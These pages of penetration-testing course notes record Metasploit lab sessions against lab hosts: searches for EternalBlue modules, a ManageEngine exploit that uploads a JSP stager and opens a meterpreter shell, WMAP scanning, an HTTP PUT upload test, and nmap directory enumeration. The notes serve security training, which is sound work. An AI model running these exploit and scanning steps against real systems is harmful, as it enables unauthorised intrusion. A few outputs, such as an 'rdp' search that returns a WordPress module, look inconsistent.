+2021-11-15 00:52:14 UTC  10.10.10.4  ICMP Timestamp Request Remote Date Disclosure            CWE-200,CVE-1999-0524,NSS-10114
+
+msf6 > search cve:2017 name:smb
+
+Matching Modules
+================
+
+   #  Name                                      Disclosure Date  Rank     Check  Description
+   -  ----                                      ---------------  ----     -----  -----------
+   0  exploit/windows/smb/ms17_010_eternalblue  2017-03-14       average  Yes    MS17-010 EternalBlue SMB Remote Windows Kernel Pool Corruption
+   1  exploit/windows/smb/ms17_010_psexec       2017-03-14       normal   Yes    MS17-010 EternalRomance/EternalSynergy/EternalChampion SMB Remote Windows Code Execution
+   2  auxiliary/admin/smb/ms17_010_command      2017-03-14       normal   No     MS17-010 EternalRomance/EternalSynergy/EternalChampion SMB Remote Windows Command Execution
+   3  auxiliary/scanner/smb/smb_ms17_010                       normal   No     MS17-010 SMB RCE Detection
+   4  exploit/windows/smb/smb_doublepulsar_rce  2017-04-14       great    Yes    SMB DOUBLEPULSAR Remote Code Execution
+
+Interact with a module by name or index. For example info 4, use 4 or use exploit/windows/smb/smb_doublepulsar_rce
+
+msf6 > search cve:2012 name:rdp
+
+Matching Modules
+================
+
+   #  Name                                      Disclosure Date  Rank     Check  Description
+   -  ----                                      ---------------  ----     -----  -----------
+   0  exploit/unix/webapp/wp_google_document_embedder_exec  2013-01-03  normal  Yes  WordPress Plugin Google Document Embedder Arbitrary File Disclosure
+
+Interact with a module by name or index. For example info 0, use 0 or use exploit/unix/webapp/wp_google_document_embedder_exec
+
+msf6 >
+
+
+PAGE 48
+======
+
+[1] EXPLOIT RUN, SESSIONS AND SYSINFO
+
+[*] Uploading JSP stager eAtKf.jsp...
+[*] Executing stager...
+[*] Sending stage (175174 bytes) to 10.10.10.4
+[!] This exploit may require manual cleanup of '../webapps/DesktopCentral/jspf/eAtKf.jsp' on the target
+[*] Exploit completed, but no session was created.
+
+msf6 exploit(windows/http/manageengine_connectionid_write) > sessions
+
+Active sessions
+===============
+
+Id  Name       Type         Information                                        Connection
+--  ----       ----         -----------                                        ----------
+1   meterpreter x86/windows NT AUTHORITY\LOCAL SERVICE @ VAGRANT-2008R2          10.10.10.5:4444 -> 10.10.10.4:51088 (10.10.10.4)
+
+msf6 exploit(windows/http/manageengine_connectionid_write) > sessions 1
+[*] Starting interaction with 1...
+
+meterpreter > sysinfo
+Computer        : VAGRANT-2008R2
+OS              : Windows 2008 R2 (6.1 Build 7601, Service Pack 1).
+Architecture    : x64
+System Language : en_US
+Domain          : WORKGROUP
+Logged On Users : 1
+Meterpreter     : x86/windows
+meterpreter > exit
+
+
+[2] WMAP
+
+WMAP
+
+  • WMAP is a powerful, feature-rich web application vulnerability scanner that
+    can be used to automate web server enumeration and scan web applications for
+    vulnerabilities.
+
+  • WMAP is available as an MSF plugin and can be loaded directly into MSF.
+
+  • WMAP is fully integrated with MSF, which consequently allows us to perform
+    web app vulnerability scanning from within the MSF.
+
+
+PAGE 49
+======
+
+[1] TARGET NETWORK CONFIGURATION AND STARTING POSTGRESQL
+
+root@attackdefense:~# ifconfig
+eth0: flags=4163<UP,BROADCAST,RUNNING,MULTICAST>  mtu 1500
+        inet 10.1.1.5  netmask 255.255.255.0  broadcast 10.1.1.255
+        ether 02:42:0a:01:01:05  txqueuelen 0  (Ethernet)
+        RX packets 155  bytes 15323 (14.9 KiB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 131  bytes 315914 (308.5 KiB)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+
+eth1: flags=4163<UP,BROADCAST,RUNNING,MULTICAST>  mtu 1500
+        inet 192.157.89.2  netmask 255.255.255.0  broadcast 192.157.89.255
+        ether 02:42:c0:9d:59:02  txqueuelen 0  (Ethernet)
+        RX packets 15  bytes 1306 (1.2 KiB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 0  bytes 0 (0.0 B)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+
+lo: flags=73<UP,LOOPBACK,RUNNING>  mtu 65536
+        inet 127.0.0.1  netmask 255.0.0.0
+        loop  txqueuelen 1000  (Local Loopback)
+        RX packets 36  bytes 3312 (3.2 KiB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 36  bytes 3312 (3.2 KiB)
+        TX errors 0  dropped 0  overruns 0  carrier 0  collisions 0
+
+root@attackdefense:~# service postgresql start
+[ ok ] Starting PostgreSQL 11 database server: main.
+root@attackdefense:~#
+
+
+[2] CREATING A WORKSPACE FOR THE WEB SCAN
+
+msf5 > workspace -a Web Scanning
+[*] Added workspace: Web Scanning
+
+
+PAGE 50
+======
+
+[1] LOADING THE WMAP PLUGIN AND ADDING A SITE
+
+msf5 > load wmap
+[WMAP 1.5.1] === et [ ] metasploit.com 2012
+[*] Successfully loaded plugin: wmap
+msf5 > wmap_
+wmap_modules  wmap_nodes  wmap_run  wmap_sites  wmap_targets  wmap_vulns
+msf5 > wmap_sites -h
+[*] Usage: wmap_sites [options]
+        -h        Display this help text
+        -a [url]  Add site (vhost,url)
+        -d [ids]  Delete sites (separate ids with space)
+        -l        List all available sites
+        -s [id]   Display site structure (vhost,url|ids) (level) (unicode output true/false)
+
+msf5 > wmap_sites -a 192.157.89.3
+[*] Site created.
+
+msf5 > wmap_targets -h
+[*] Usage: wmap_targets [options]
+        -h        Display this help text
+        -t [urls] Define target sites (vhost1,url[space]vhost2,url)
+        -d [ids]  Define target sites (id1, id2, id3 ...)
+        -c        Clean target sites list
+        -l        List all target sites
+
+msf5 > wmap_targets -t http://192.157.89.3
+msf5 >
+
+
+[2] LISTING WMAP SITES AND TARGETS
+
+msf5 > wmap_sites -l
+[*] Available sites
+=============
+
+ Id  Host          Vhost         Port  SSL   Path
+ --  ----          -----         ----  ---   ----
+ 0   192.157.89.3  192.157.89.3  80    false
+
+msf5 > wmap_targets -l
+[*] Defined targets
+===============
+
+ Id  Vhost         Host          Port  SSL   Path
+ --  -----         ----          ----  ---   ----
+ 0   192.157.89.3  192.157.89.3  80    false
+
+
+PAGE 51
+======
+
+[1] WMAP_RUN -T (LIST THE TESTING MODULES)
+
+msf5 > wmap_run -t
+[*] Testing target:
+[*]  Site: 192.157.89.3 (192.157.89.3)
+[*]  Port: 80 SSL: false
+[*] Testing started. 2021-11-15 23:13:50 +0000
+[*] Loading wmap modules...
+[*] 39 wmap enabled modules loaded.
+
+=[ SSL testing ]=
+[*] Target is not SSL. SSL modules disabled.
+
+=[ Web Server testing ]=
+[*] Module auxiliary/scanner/http/http_version
+[*] Module auxiliary/scanner/http/open_proxy
+[*] Module auxiliary/admin/http/tomcat_administration
+[*] Module auxiliary/admin/http/tomcat_utf8_traversal
+[*] Module auxiliary/scanner/http/drupal_views_user_enum
+[*] Module auxiliary/scanner/http/frontpage_login
+[*] Module auxiliary/scanner/http/host_header_injection
+[*] Module auxiliary/scanner/http/options
+[*] Module auxiliary/scanner/http/robots_txt
+[*] Module auxiliary/scanner/http/scraper
+[*] Module auxiliary/scanner/http/svn_scanner
+[*] Module auxiliary/scanner/http/trace
+
+
+PAGE 52
+======
+
+[1] WMAP_RUN -E (RUN ALL ENABLED MODULES)
+
+msf5 > wmap_run -e
+[*] Using ALL wmap enabled modules.
+[-] NO WMAP NODES DEFINED. Executing local modules
+[*] Testing target:
+[*]  Site: 192.157.89.3 (192.157.89.3)
+[*]  Port: 80 SSL: false
+[*] Testing started. 2021-11-15 23:16:50 +0000
+
+=[ SSL testing ]=
+[*] Target is not SSL. SSL modules disabled.
+
+=[ Web Server testing ]=
+[*] Module auxiliary/scanner/http/http_version
+[+] 192.157.89.3:80 Apache/2.4.18 (Ubuntu)
+[*] Module auxiliary/scanner/http/open_proxy
+[*] Module auxiliary/admin/http/tomcat_administration
+[*] Module auxiliary/admin/http/tomcat_utf8_traversal
+[*] Attempting to connect to 192.157.89.3:80
+[+] No File(s) found
+[*] Module auxiliary/scanner/http/drupal_views_user_enum
+
+
+PAGE 53
+======
+
+[1] WMAP_VULNS (WEB VULNERABILITIES TABLE)
+
+msf5 > wmap_vulns -h
+[*] Usage: wmap_vulns [options]
+        -h  Display this help text
+        -l  Display web vulns table
+
+msf5 > wmap_vulns -l
+[*] + [192.157.89.3] (192.157.89.3): scraper /
+[+] scraper Scraper
+[*] |  GET Apache2 Ubuntu Default Page: It works
+
+[*] + [192.157.89.3] (192.157.89.3): directory /pro/
+[+] directory Directory found.
+[*] |  GET Res code: 200
+
+[*] + [192.157.89.3] (192.157.89.3): directory /cgi-bin/
+[+] directory Directory found.
+[*] |  GET Res code: 200
+
+[*] + [192.157.89.3] (192.157.89.3): directory /data/
+[+] directory Directory found.
+[*] |  GET Res code: 200
+
+[*] + [192.157.89.3] (192.157.89.3): directory /downloads/
+[+] directory Directory found.
+[*] |  GET Res code: 200
+
+[*] + [192.157.89.3] (192.157.89.3): directory /doc/
+[+] directory Directory found.
+[*] |  GET Res code: 200
+
+
+PAGE 54
+======
+
+[1] HTTP_PUT MODULE — UPLOAD TEST AGAINST THE WEB SERVER
+
+Module options (auxiliary/scanner/http/http_put):
+
+Name      Current Setting        Required  Description
+----      ---------------        --------  -----------
+ACTION    PUT                    yes       PUT or DELETE
+FILEDATA  msf test file          no        The data to upload into the file
+FILENAME  msf_http_put_test.txt  yes       The file to attempt to write or delete
+PATH      /                      yes       The path to attempt to write or delete
+Proxies                          no        A proxy chain of format type:host:port[,type:host:port][...]
+RHOSTS    192.157.89.3          yes       The target address range or CIDR identifier
+RPORT     80                     yes       The target port (TCP)
+SSL       false                  no        Negotiate SSL/TLS for outgoing connections
+THREADS   1                      yes       The number of concurrent threads
+VHOST                            no        HTTP server virtual host
+
+Auxiliary action:
+
+Name  Description
+----  -----------
+PUT
+
+msf5 auxiliary(scanner/http/http_put) > run
+
+[-] 192.157.89.3: File doesn't seem to exist. The upload probably failed
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+
+msf5 auxiliary(scanner/http/http_put) > set PATH /data/
+PATH => /data/
+msf5 auxiliary(scanner/http/http_put) > run
+
+[+] File uploaded: http://192.157.89.3:80/data/msf_http_put_test.txt
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+msf5 auxiliary(scanner/http/http_put) >
+
+
+PAGE 55
+======
+
+[1] LAB — NMAP http-enum AGAINST target.ine.local
+
+root@INE:~# nmap http://target.ine.local -sC --script http-enum
+Starting Nmap 7.92 ( https://nmap.org ) at 2026-11-10 16:25 IST
+Unable to split netmask from target expression: "http://target.ine.local"
+WARNING: No targets were specified, so 0 hosts scanned.
+Nmap done: 0 IP addresses (0 hosts up) scanned in 0.22 seconds
+
+root@INE:~# nmap target.ine.local -sC --script http-enum
+Starting Nmap 7.92 ( https://nmap.org ) at 2026-11-10 16:25 IST
+Nmap scan report for target.ine.local (192.194.176.3)
+Host is up (0.000026s latency).
+Not shown: 998 closed tcp ports (reset)
+PORT     STATE SERVICE
+80/tcp   open  http
+| http-enum:
+|   /test/: Test page
+|   /robots.txt: Robots file
+|   /phpinfo.php: Possible information file
+|   /phpmyadmin/: phpMyAdmin
+|   /.git/HEAD: Git folder
+|   /classes/: Potentially interesting directory w/ listing on 'apache/2.4.7 (ubuntu)'
+|   /config/: Potentially interesting directory w/ listing on 'apache/2.4.7 (ubuntu)'
+|   /data/: Potentially interesting directory w/ listing on 'apache/2.4.7 (ubuntu)'
+|   /documentation/: Potentially interesting directory w/ listing on 'apache/2.4.7 (ubuntu)'
+|   /images/: Potentially interesting directory w/ listing on 'apache/2.4.7 (ubuntu)'
+|   /includes/: Potentially interesting directory w/ listing on 'apache/2.4.7 (ubuntu)'
+|   /javascript/: Potentially interesting directory w/ listing on 'apache/2.4.7 (ubuntu)'
+|   /passwords/: Potentially interesting directory w/ listing on 'apache/2.4.7 (ubuntu)'
+|_  /styles/: Potentially interesting directory w/ listing on 'apache/2.4.7 (ubuntu)'
+3306/tcp open  mysql
+MAC Address: 02:42:C0:C2:B0:03 (Unknown)
+Nmap done: 1 IP address (1 host up) scanned in 0.88 seconds
+root@INE:~#
+
